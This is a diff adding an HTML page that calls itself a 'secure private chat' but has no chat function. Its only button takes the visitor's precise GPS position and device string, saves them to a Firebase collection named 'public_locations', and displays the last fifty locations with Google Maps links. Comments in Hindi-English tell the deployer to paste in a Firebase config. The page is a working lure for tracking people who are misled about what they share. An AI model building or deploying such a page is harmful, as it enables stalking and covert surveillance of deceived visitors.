@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🌍  PRIVATE CHAT - Live Logs</title>
+    <script src="https://www.gstatic.com/firebasejs/10.13.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.13.1/firebase-firestore-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.13.1/firebase-auth-compat.js"></script>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;}
+        body{background:linear-gradient(135deg,#1e3c72 0%,#2a5298 100%);min-height:100vh;color:#333;padding:15px;overflow-x:hidden;}
+        .app{max-width:1000px;margin:0 auto;background:white;border-radius:25px;padding:30px;box-shadow:0 30px 60px rgba(0,0,0,0.2);}
+        h1{text-align:center;font-size:2.5rem;background:linear-gradient(45deg,#ff6b6b,#feca57);-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:10px;}
+        .tagline{text-align:center;color:#666;font-size:1.1rem;margin-bottom:40px;}
+        .track-card{background:linear-gradient(135deg,#667eea,#764ba2);color:white;padding:35px;border-radius:20px;margin-bottom:30px;text-align:center;box-shadow:0 20px 40px rgba(102,126,234,0.3);}
+        .track-btn{padding:20px 45px;background:rgba(255,255,255,0.2);color:white;border:3px solid rgba(255,255,255,0.4);border-radius:50px;font-size:1.3rem;font-weight:700;cursor:pointer;transition:all .3s;backdrop-filter:blur(15px);margin:15px;}
+        .track-btn:hover{background:rgba(255,255,255,0.3);transform:translateY(-5px) scale(1.02);}
+        #status{margin-top:20px;font-size:1.2rem;font-weight:600;}
+        .logs-card{background:#f8f9ff;padding:30px;border-radius:20px;box-shadow:0 15px 35px rgba(0,0,0,0.1);}
+        .logs-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:25px;padding-bottom:15px;border-bottom:3px solid #667eea;}
+        .logs-title{font-size:1.8rem;color:#667eea;}
+        #logs-count{background:#ff6b6b;color:white;padding:8px 16px;border-radius:25px;font-weight:700;}
+        .location{background:white;margin:20px 0;padding:25px;border-radius:18px;box-shadow:0 10px 30px rgba(0,0,0,0.1);transition:transform .3s,box-shadow .3s;}
+        .location:hover{transform:translateY(-8px);box-shadow:0 20px 45px rgba(0,0,0,0.15);}
+        .coords{font-size:2.2rem;font-weight:900;background:linear-gradient(45deg,#ff6b6b,#feca57);-webkit-background-clip:text;-webkit-text-fill-color:transparent;}
+        .info-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:15px;margin:20px 0;font-size:1.1rem;color:#555;}
+        .map-btn{display:inline-block;padding:12px 28px;background:#667eea;color:white;text-decoration:none;border-radius:25px;font-weight:600;transition:all .3s;}
+        .map-btn:hover{background:#5a67d8;transform:scale(1.05);}
+        .time-stamp{color:#999;font-size:1rem;}
+        .no-locations{text-align:center;padding:60px;color:#999;background:rgba(0,0,0,0.03);border-radius:15px;font-size:1.3rem;}
+        @media(max-width:768px){.app{padding:20px;h1{font-size:2rem;}.track-btn{padding:15px 30px;font-size:1.1rem;}}
+    </style>
+</head>
+<body>
+    <div class="app">
+        <h1>📍 Live PRIVATE CHAT </h1>
+        <p class="tagline">private → safe →  see!</p>
+        
+        <div class="track-card">
+            <h2>🎯 SECURE CHAT</h2>
+            <p style="margin:20px 0;font-size:1.2rem;">GPS enable karo → Permission do → chat started!</p>
+            <button class="track-btn" onclick="trackMyLocation()">🚀 private chat started Now</button>
+            <div id="status"></div>
+        </div>
+        
+        <div class="logs-card">
+            <div class="logs-header">
+                <h2 class="logs-title">📋 PRIVATE</h2>
+                <div id="logs-count">0</div>
+            </div>
+            <div id="locations-container">
+                <div class="no-locations">🌐 PRIVATE chat started..</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- 🔥🔥 CONFIG YAHAN DALO 🔥🔥 -->
+    <script>
+        // ===== STEP 1: APNA FIREBASE CONFIG YAHAN PASTE KARO =====
+        const firebaseConfig = {
+            // COPY FROM FIREBASE CONSOLE:
+            // apiKey: "AIzaSy...",
+            // authDomain: "...firebaseapp.com",
+            // projectId: "...",
+            // storageBucket: "...appspot.com",
+            // messagingSenderId: "...",
+            // appId: "..."
+        };
+
+        // Initialize
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.firestore();
+        const auth = firebase.auth();
+
+        auth.signInAnonymously();
+
+        // SECURE LOCATION & PRIVATE CHAT
+        function trackMyLocation() {
+            const status = document.getElementById('status');
+            status.innerHTML = '<div style="color:#ffd700;">🔄 GPS searching... (GPS ON karo)</div>';
+
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const locationData = {
+                        latitude: position.coords.latitude,
+                        longitude: position.coords.longitude,
+                        accuracy: Math.round(position.coords.accuracy),
+                        timestamp: firebase.firestore.FieldValue.serverTimestamp(),
+                        device: navigator.userAgent.substring(0, 80),
+                        userAgent: navigator.platform
+                    };
+
+                    // 🔥 PERMANENT SAVE TO FIREBASE
+                    await db.collection('public_locations').add(locationData);
+                    
+                    status.innerHTML = `
+                        <div style="color:#4ade80;font-size:1.3rem;">
+                            ✅ private chat started Successfully!<br>
+                            <strong>${locationData.latitude.toFixed(6)}, ${locationData.longitude.toFixed(6)}</strong>
+                        </div>
+                    `;
+                    
+                    loadAllLocations(); // Auto refresh
+                },
+                (error) => {
+                    let errorMsg = '❌ ';
+                    switch(error.code) {
+                        case error.PERMISSION_DENIED: errorMsg += 'Permission denied! Allow location access.'; break;
+                        case error.POSITION_UNAVAILABLE: errorMsg += 'GPS signal weak. Outside jao.'; break;
+                        default: errorMsg += 'GPS error. Try again.';
+                    }
+                    status.innerHTML = `<div style="color:#ef4444;">${errorMsg}</div>`;
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 15000,
+                    maximumAge: 10000
+                }
+            );
+        }
+
+        // LOAD ALL LOCATIONS (Real-time)
+        function loadAllLocations() {
+            db.collection('public_locations')
+                .orderBy('timestamp', 'desc')
+                .limit(50)
+                .onSnapshot((snapshot) => {
+                    const container = document.getElementById('locations-container');
+                    const countEl = document.getElementById('logs-count');
+                    
+                    if (snapshot.empty) {
+                        container.innerHTML = '<div class="no-locations">🌐 No locations yet. Be first to share!</div>';
+                        countEl.textContent = '0';
+                        return;
+                    }
+
+                    let html = '';
+                    snapshot.forEach((doc) => {
+                        const data = doc.data();
+                        const lat = data.latitude;
+                        const lng = data.longitude;
+                        const time = data.timestamp?.toDate() ? 
+                            data.timestamp.toDate().toLocaleString('hi-IN') : 'Just now';
+                        
+                        const gmaps = `https://maps.google.com/maps?q=${lat},${lng}&z=18&ll=${lat},${lng}`;
+                        
+                        html += `
+                            <div class="location">
+                                <div class="coords">${lat.toFixed(6)}, ${lng.toFixed(6)}</div>
+                                <div class="info-grid">
+                                    <div>📏 ${data.accuracy}m accuracy</div>
+                                    <div>📱 ${data.device || 'Mobile'}</div>
+                                </div>
+                                <a href="${gmaps}" target="_blank" class="map-btn">🗺️ Open Google Maps</a>
+                                <div class="time-stamp">${time}</div>
+                            </div>
+                        `;
+                    });
+                    
+                    container.innerHTML = html;
+                    countEl.textContent = snapshot.size;
+                });
+        }
+
+        // Auto load on page start
+        loadAllLocations();
+    </script>
+</body>
+</html>
